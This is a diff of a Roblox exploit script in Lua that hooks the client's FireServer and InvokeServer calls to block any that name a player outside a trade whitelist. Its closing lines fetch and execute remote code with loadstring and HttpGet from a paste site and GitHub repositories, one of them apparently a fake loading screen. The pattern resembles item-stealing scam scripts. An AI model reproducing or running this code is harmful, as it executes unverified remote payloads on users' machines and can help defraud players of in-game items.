@@ -8,7 +8,7 @@ local player = Players.LocalPlayer
 ------------------------------------------------
 local WAIT_TIME = 45
 local DEBUG = true -- prints a warning when a call is blocked
-local TRADE_WHITELIST = { "fsffewwvvs", "owoeuehnene" } -- lowercase
+local TRADE_WHITELIST = { "username1", "username2" } -- lowercase
 
 ------------------------------------------------
 -- HELPERS
@@ -28,8 +28,12 @@ end
 local function playerFrom(v)
 	local t = typeof(v)
 	if t == "Instance" and v:IsA("Player") then return v end
-	if t == "string" then return nameToPlayer(v) end
 	if t == "number" and v > 10000 then return Players:GetPlayerByUserId(v) end
+	if t == "string" then
+		local id = tonumber(v)
+		if id and id > 10000 then return Players:GetPlayerByUserId(id) end
+		return nameToPlayer(v)
+	end
 end
 
 -- "allowed" / "blocked" / nil (no player in args)
@@ -53,21 +57,43 @@ local function tradeCheck(v, depth)
 	return "blocked"
 end
 
+local function shouldBlock(self, ...)
+	for _, a in {...} do
+		if tradeCheck(a) == "blocked" then
+			if DEBUG then warn("[Filter] blocked:", self:GetFullName()) end
+			return true
+		end
+	end
+	return false
+end
+
 ------------------------------------------------
 -- HOOK (runs before any script loads)
 ------------------------------------------------
+-- Layer 1: direct function hooks (catches cached FireServer)
+pcall(function()
+	local re = Instance.new("RemoteEvent")
+	local rf = Instance.new("RemoteFunction")
+
+	local oldFire
+	oldFire = hookfunction(re.FireServer, newcclosure(function(self, ...)
+		if shouldBlock(self, ...) then return end
+		return oldFire(self, ...)
+	end))
+
+	local oldInvoke
+	oldInvoke = hookfunction(rf.InvokeServer, newcclosure(function(self, ...)
+		if shouldBlock(self, ...) then return end
+		return oldInvoke(self, ...)
+	end))
+end)
+
+-- Layer 2: __namecall
 local old
 old = hookmetamethod(game, "__namecall", newcclosure(function(self, ...)
 	local m = getnamecallmethod()
-	if m == "FireServer" or m == "InvokeServer" then
-		for _, a in {...} do
-			if tradeCheck(a) == "blocked" then
-				if DEBUG then
-					warn("[Filter] blocked:", self:GetFullName())
-				end
-				return
-			end
-		end
+	if (m == "FireServer" or m == "InvokeServer") and shouldBlock(self, ...) then
+		return
 	end
 	return old(self, ...)
 end))
@@ -78,6 +104,6 @@ end))
 pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/fIpHlTbrCh/0"))() end)
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ManuScriptxHub/loading-screen/refs/heads/main/aaloading"))() end)
 
-task.wait(45)
+task.wait(WAIT_TIME)
 
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/hanniii1/Loader/refs/heads/main/BFLoader.lua"))() end)
